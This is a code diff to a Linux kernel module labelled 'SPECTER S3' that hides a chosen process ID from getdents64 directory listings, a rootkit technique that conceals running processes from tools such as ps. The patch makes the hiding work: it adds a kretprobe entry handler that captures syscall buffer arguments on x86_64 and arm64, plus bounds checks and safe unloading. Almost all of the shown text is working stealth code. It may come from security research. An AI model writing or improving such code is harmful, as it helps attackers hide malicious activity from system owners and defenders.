@@ -9,6 +9,13 @@
  * root. Direct access to /proc/<pid> still works if the PID is known.
  *
  * Requires Linux 5.8+ (copy_from_user_nofault/copy_to_user_nofault).
+ *
+ * Note on the syscall wrapper: the kernel probes `__x64_sys_getdents64` /
+ * `__arm64_sys_getdents64`, whose only C argument is a pointer to the pt_regs
+ * of the user-space syscall. The user buffer and length live inside that
+ * pointed-to pt_regs (->si / ->dx on x86_64, ->regs[1] / ->regs[2] on arm64),
+ * and caller-saved registers are clobbered by the time the kretprobe return
+ * handler runs, so the entry handler captures them into per-instance data.
  */
 #include <linux/module.h>
 #include <linux/kernel.h>
@@ -23,6 +30,7 @@
 MODULE_LICENSE("GPL");
 MODULE_AUTHOR("infosec-gr");
 MODULE_DESCRIPTION("SPECTER S3: hide a PID from getdents64 listings");
+MODULE_VERSION("1.0.0");
 
 static ulong hidden_pid = 0;
 module_param(hidden_pid, ulong, 0644);
@@ -37,16 +45,23 @@ struct linux_dirent64_local {
 };
 
 #ifdef CONFIG_X86_64
-#define SYSCALL_ARG2(regs) ((regs)->si)
-#define SYSCALL_ARG3(regs) ((regs)->dx)
 #define GETDENTS_SYMBOL "__x64_sys_getdents64"
+#define SYSCALL_PTREGS(regs) ((struct pt_regs *)(regs)->di)
+#define SYSCALL_UBUF(sys_regs) ((void __user *)(sys_regs)->si)
+#define SYSCALL_COUNT(sys_regs) ((size_t)(sys_regs)->dx)
 #elif defined(CONFIG_ARM64)
-#define SYSCALL_ARG2(regs) ((regs)->regs[1])
-#define SYSCALL_ARG3(regs) ((regs)->regs[2])
 #define GETDENTS_SYMBOL "__arm64_sys_getdents64"
+#define SYSCALL_PTREGS(regs) ((struct pt_regs *)(regs)->regs[0])
+#define SYSCALL_UBUF(sys_regs) ((void __user *)(sys_regs)->regs[1])
+#define SYSCALL_COUNT(sys_regs) ((size_t)(sys_regs)->regs[2])
 #else
 #error "specter_hide: only x86_64 and arm64 are supported"
 #endif
+
+struct getdents_args {
+	u64 ubuf;
+	u64 count;
+};
 
 static int is_hidden_dirent(const char *name)
 {
@@ -65,9 +80,21 @@ static int is_hidden_dirent(const char *name)
 	return value == hidden_pid;
 }
 
+static int getdents_entry_handler(struct kretprobe_instance *ri,
+				  struct pt_regs *regs)
+{
+	struct getdents_args *args = (struct getdents_args *)ri->data;
+	struct pt_regs *sys_regs = SYSCALL_PTREGS(regs);
+
+	args->ubuf = (u64)(unsigned long)SYSCALL_UBUF(sys_regs);
+	args->count = (u64)SYSCALL_COUNT(sys_regs);
+	return 0;
+}
+
 static int getdents_ret_handler(struct kretprobe_instance *ri,
 				struct pt_regs *regs)
 {
+	const struct getdents_args *args = (const struct getdents_args *)ri->data;
 	long ret = (long)regs_return_value(regs);
 	void __user *ubuf;
 	size_t count, offset = 0, out = 0;
@@ -76,9 +103,9 @@ static int getdents_ret_handler(struct kretprobe_instance *ri,
 	if (!hidden_pid || ret <= 0)
 		return 0;
 
-	ubuf = (void __user *)SYSCALL_ARG2(regs);
-	count = (size_t)SYSCALL_ARG3(regs);
-	if ((size_t)ret > count || ret > (1 << 20))
+	ubuf = (void __user *)(unsigned long)args->ubuf;
+	count = (size_t)args->count;
+	if (!ubuf || count == 0 || (size_t)ret > count || ret > (1 << 20))
 		return 0;
 
 	buf = kmalloc((size_t)ret, GFP_ATOMIC);
@@ -116,8 +143,12 @@ static int getdents_ret_handler(struct kretprobe_instance *ri,
 
 static struct kretprobe getdents_krp = {
 	.handler = getdents_ret_handler,
+	.entry_handler = getdents_entry_handler,
+	.data_size = sizeof(struct getdents_args),
 	.maxactive = 64,
 };
+
+static bool registered;
 
 static int __init specter_hide_init(void)
 {
@@ -135,6 +166,7 @@ static int __init specter_hide_init(void)
 		       GETDENTS_SYMBOL, ret);
 		return ret;
 	}
+	registered = true;
 
 	pr_info("specter_hide: hiding pid %lu from getdents64\n", hidden_pid);
 	return 0;
@@ -142,7 +174,10 @@ static int __init specter_hide_init(void)
 
 static void __exit specter_hide_exit(void)
 {
-	unregister_kretprobe(&getdents_krp);
+	if (registered) {
+		unregister_kretprobe(&getdents_krp);
+		registered = false;
+	}
 	pr_info("specter_hide: unloaded\n");
 }
 
